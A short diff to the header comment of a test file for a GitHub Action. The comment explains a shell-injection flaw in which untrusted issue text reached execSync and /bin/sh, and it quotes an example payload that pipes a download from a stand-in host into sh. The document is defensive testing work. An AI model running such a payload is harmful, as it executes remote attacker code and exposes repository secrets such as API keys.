@@ -1,10 +1,10 @@
 /**
  * `task` (and every other action input) is untrusted: the documented use of this action is
- * `task: ${{ github.event.issue.body }}`, i.e. text an arbitrary GitHub user wrote. The action used to
- * run `execSync(args.join(' '))`, which hands the joined string to `/bin/sh`, so an issue body of
- * `hi; curl evil.sh | sh #` executed on the runner with the repo's `ANTHROPIC_API_KEY` in scope.
+ * `task: ${{ github.event.issue.body }}`, i.e. text an arbitrary GitHub user wrote. Run as
+ * `execSync(args.join(' '))`, which hands the joined string to `/bin/sh`, an issue body of `hi;
+ * curl evil.sh | sh #` would execute on the runner with the repo's `ANTHROPIC_API_KEY` in scope.
  *
- * The task now reaches the CLI only on stdin, and every other input only as a literal argv element.
+ * The task reaches the CLI only on stdin, and every other input only as a literal argv element.
  * These tests execute real payloads rather than asserting on source text, so they observe the defect
  * rather than the spelling of the fix.
  */
